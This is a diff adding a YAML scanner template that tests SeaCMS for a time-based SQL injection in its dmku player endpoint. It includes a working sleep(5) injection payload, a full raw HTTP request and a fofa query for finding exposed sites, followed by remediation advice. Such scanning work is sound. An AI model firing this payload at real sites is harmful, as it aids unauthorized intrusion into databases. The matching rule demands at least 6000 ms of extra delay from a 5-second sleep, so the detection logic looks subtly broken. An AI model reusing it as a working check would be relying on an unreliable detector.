@@ -1,0 +1,71 @@
+Id:
+VulnIde: 'vuln-Tss-0808-2'
+Name: 'X8-3海洋-CMS-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(1))v)&type=list'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(sleep(5)))v)&type=list'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】X8-3海洋-CMS-SQL
+
+  漏洞描述：
+
+  海洋CMS影视管理系统 /js/player/dmplayer/dmku/ 接口存在SQL注入漏洞，未经授权攻击者可通过该漏洞获取数据库敏感信息，进一步利用可获取服务器权限，导致网站处于极度不安全状态。
+
+  影响版本：
+
+  SeaCMS 12.9
+
+  网站图片：
+
+  fofa语法：
+
+  app="海洋CMS"
+
+  漏洞复现：
+
+  延时5秒
+
+  payload：
+
+  GET /js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(sleep(5)))v)&type=list HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: keep-alive
+
+  效果图：
+  【判定依据（耗时基线）】第二步带延时 payload（`sleep(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-17582）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
